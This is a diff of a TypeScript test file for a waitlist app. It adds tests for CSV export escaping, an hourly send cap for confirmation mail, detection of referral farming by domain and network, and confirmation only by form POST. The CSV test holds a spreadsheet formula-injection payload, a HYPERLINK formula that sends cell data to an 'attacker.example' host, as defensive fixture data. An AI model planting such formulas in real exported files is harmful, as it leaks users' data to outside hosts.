@@ -1,10 +1,13 @@
 import assert from 'node:assert/strict'
+import { readFileSync } from 'node:fs'
 import { afterEach, test } from 'node:test'
 import { scrubAnalyticsEvent } from './analytics'
+import { csv } from './csv'
 import { emailDriver } from './email'
 import { emailKey } from './email-key'
 import { describeError } from './log'
-import { isSelfReferral } from './referral'
+import { SEND_LIMITS, isLimited } from './rate-limit'
+import { isFarmedReferral, isSelfReferral, registeredDomain } from './referral'
 import { secret } from './crypto'
 
 const ENV_KEYS = ['NODE_ENV', 'EMAIL_DRIVER', 'VERCEL', 'SITE_ALLOW_UNREADY_BRAND', 'WAITLIST_SECRET'] as const
@@ -75,4 +78,56 @@ test('WAITLIST_SECRET is required in production even for a local preview build',
   assert.equal(secret(), 'k')
   setEnv({ NODE_ENV: 'development' })
   assert.equal(typeof secret(), 'string')
+})
+
+test('waitlist export (INFRA-2): cells that start like a formula get a leading quote', () => {
+  const evil = '=HYPERLINK("https://attacker.example/?d="&A2,"Open")'
+  assert.equal(csv(evil), `"'=HYPERLINK(""https://attacker.example/?d=""&A2,""Open"")"`)
+  for (const v of ['=1+1', '+1', '-2+3@example.com', '@SUM(A1)', '\tcmd', '\rcmd']) assert.match(csv(v), /^"?'/, JSON.stringify(v))
+  assert.equal(csv('news.example'), 'news.example')
+  assert.equal(csv(12), '12')
+  assert.equal(csv(null), '')
+  assert.equal(csv(['health', 'mind']), 'health mind')
+  assert.equal(csv('a,b'), '"a,b"')
+})
+
+test('send cap (INFRA-3): all confirm mails together are limited per hour', () => {
+  const now = 1_000_000_000_000
+  const max = SEND_LIMITS[0].max
+  const sends = (n: number, ago: number) => Array.from({ length: n }, () => now - ago)
+  assert.equal(isLimited(sends(max - 1, 1000), SEND_LIMITS, now), false)
+  assert.equal(isLimited(sends(max, 1000), SEND_LIMITS, now), true)
+  assert.equal(isLimited(sends(max, 61 * 60_000), SEND_LIMITS, now), false)
+})
+
+test('referral farming (INFRA-3): one friend per network, a few per private domain, any number from public providers', () => {
+  const friend = (email: string, ipHash: string) => ({ email, ipHash })
+  assert.equal(isFarmedReferral([], friend('a1@x.example', 'n1')), false)
+  assert.equal(isFarmedReferral([friend('a1@x.example', 'n1')], friend('b@y.example', 'n1')), true)
+  const catchAll = [friend('a1@x.example', 'n1'), friend('a2@x.example', 'n2')]
+  assert.equal(isFarmedReferral(catchAll, friend('a3@X.example', 'n3')), true)
+  assert.equal(isFarmedReferral(catchAll, friend('a3@y.example', 'n3')), false)
+  // A catch-all domain answers for its subdomains too: they are one domain, not many.
+  const subdomains = [friend('a1@x.example.com', 'n1'), friend('a2@y.example.com', 'n2')]
+  assert.equal(isFarmedReferral(subdomains, friend('a3@z.example.com', 'n3')), true)
+  assert.equal(isFarmedReferral([friend('a1@x.example.co.uk', 'n1'), friend('a2@y.example.co.uk', 'n2')], friend('a3@z.example.co.uk', 'n3')), true)
+  assert.equal(isFarmedReferral([friend('a1@x.example.co.uk', 'n1'), friend('a2@y.example.co.uk', 'n2')], friend('a3@other.co.uk', 'n3')), false)
+  const gmail = [friend('a1@gmail.com', 'n1'), friend('a2@gmail.com', 'n2')]
+  assert.equal(isFarmedReferral(gmail, friend('a3@gmail.com', 'n3')), false)
+})
+
+test('confirm page (INFRA-4): a click posts the form, nothing confirms on load', () => {
+  const page = readFileSync(new URL('../app/w/[token]/page.tsx', import.meta.url), 'utf8')
+  assert.match(page, /<form method="post" action="\/api\/waitlist\/confirm">/)
+  assert.doesNotMatch(page, /<noscript>\s*<form method="post" action="\/api\/waitlist\/confirm"/)
+  const client = readFileSync(new URL('../components/status-client.tsx', import.meta.url), 'utf8')
+  assert.doesNotMatch(client, /waitlist\/confirm/)
+})
+
+test('registeredDomain (INFRA-3): last two labels, three under a category such as co.uk', () => {
+  assert.equal(registeredDomain('a@mail.Example.com'), 'example.com')
+  assert.equal(registeredDomain('a@example.com'), 'example.com')
+  assert.equal(registeredDomain('a@shop.example.co.uk'), 'example.co.uk')
+  assert.equal(registeredDomain('a@sub.example.ac.in'), 'example.ac.in')
+  assert.equal(registeredDomain('a@example.co'), 'example.co')
 })
